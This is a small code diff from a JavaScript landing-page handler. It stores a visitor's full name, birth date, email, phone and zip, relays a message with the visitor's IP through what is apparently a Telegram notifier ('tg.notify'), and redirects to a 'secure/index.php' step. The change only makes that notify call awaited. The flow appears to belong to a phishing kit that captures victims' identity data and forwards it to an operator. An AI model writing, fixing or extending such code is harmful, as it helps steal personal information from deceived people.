@@ -50,7 +50,7 @@ async function landing(req, res, S) {
     S.vtoken = vtoken;
     Object.assign(S, { last_page: 'phone', full_name: fullname, birth_date: dob, email, phone, zip, lang });
 
-    tg.notify(req, message, ip);
+    await tg.notify(req, message, ip);
 
     const next = 'secure/index.php?redirection=choose&t=' + vtoken;
     if (f.direct) return page.redirect(res, next);
